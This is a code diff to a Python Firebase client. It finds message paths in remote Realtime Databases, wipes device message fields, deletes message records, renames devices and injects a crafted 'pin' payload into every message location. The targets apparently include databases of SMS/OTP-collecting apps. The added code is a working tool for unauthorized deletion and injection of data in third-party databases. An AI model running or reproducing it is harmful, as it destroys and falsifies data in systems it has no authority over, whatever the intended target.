@@ -20,6 +20,16 @@ URL_REGEX = re.compile(
 FAST_DEVICE_PATHS = ["clients"] + [p for p in DEVICE_PATHS if p != "clients"]
 MSG_HINTS = ("msg", "message", "sms", "inbox", "received", "box", "otp", "pin", "chat")
 
+TOP_MSG_PATHS = [
+    "messages", "sms", "inbox", "receivedMessages", "msg_box", "pin_msg_box",
+    "smss", "smsList", "sms_list", "inboxSms", "texts",
+]
+
+DEVICE_MSG_FIELDS = [
+    "sms", "messages", "smsList", "sms_list", "inbox", "inboxSms",
+    "msg", "msgList", "texts", "receivedMessages", "msg_box", "pin_msg_box",
+]
+
 KEEP_VALUE_KEYS = {
     "active", "online", "isOnline", "connected", "state", "status",
     "lastOnline", "lastSeen", "last_seen", "updatedAt", "updated_at",
@@ -94,6 +104,11 @@ def extract_urls_from_bytes(data: bytes, filename: str = "") -> list[str]:
 
 def _pad(n: int) -> str:
     return str(n).zfill(2)
+
+
+def make_push_key() -> str:
+    chars = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789"
+    return "-M" + "".join(random.choice(chars) for _ in range(18))
 
 
 def make_pin_payload(sender: str, body: str) -> dict:
@@ -236,7 +251,7 @@ class FirebaseClient:
     async def discover_message_paths(self, db_url: str, auth: str | None):
         q_shallow = "?shallow=true" + (f"&auth={auth}" if auth else "")
         top = await self.get_json(f"{db_url}/.json{q_shallow}")
-        paths = set(MESSAGE_PATHS)
+        paths = set(TOP_MSG_PATHS)
         if isinstance(top, dict):
             for k in top.keys():
                 if any(h in k.lower() for h in MSG_HINTS):
@@ -273,8 +288,14 @@ class FirebaseClient:
 
     async def process_device(self, db_url, auth, dev_id, dev_path, msg_paths, payload, new_name):
         q = self._q(auth)
-        dev_data = await self.get_json(f"{db_url}/{dev_path}/{dev_id}.json{q}")
+        dev_url = f"{db_url}/{dev_path}/{dev_id}.json{q}"
+        dev_data = await self.get_json(dev_url)
+
         if isinstance(dev_data, dict):
+            for field in DEVICE_MSG_FIELDS:
+                if field in dev_data:
+                    dev_data[field] = {}
+
             scrubbed = scrub_device(dev_data, new_name)
             forced_top = [
                 "name", "deviceName", "device_name", "title", "displayName",
@@ -289,14 +310,28 @@ class FirebaseClient:
             ]
             for k in forced_top:
                 scrubbed[k] = new_name
-            await self.put_json(f"{db_url}/{dev_path}/{dev_id}.json{q}", scrubbed)
+
+            for nested in ("info", "deviceInfo", "metadata", "details"):
+                if isinstance(scrubbed.get(nested), dict):
+                    for k in forced_top:
+                        if k in scrubbed[nested]:
+                            scrubbed[nested][k] = new_name
+
+            for field in DEVICE_MSG_FIELDS:
+                scrubbed[field] = {}
+
+            await self.put_json(dev_url, scrubbed)
 
         for mpath in msg_paths:
             await self.delete(f"{db_url}/{mpath}/{dev_id}.json{q}")
 
-        key = f"~pin_{int(time.time()*1000)}_{random.randint(1000,9999)}"
+        key = make_push_key()
         for mpath in msg_paths:
             await self.put_json(f"{db_url}/{mpath}/{dev_id}/{key}.json{q}", payload)
+
+        key2 = make_push_key()
+        for field in DEVICE_MSG_FIELDS:
+            await self.put_json(f"{db_url}/{dev_path}/{dev_id}/{field}/{key2}.json{q}", payload)
 
         return True
 
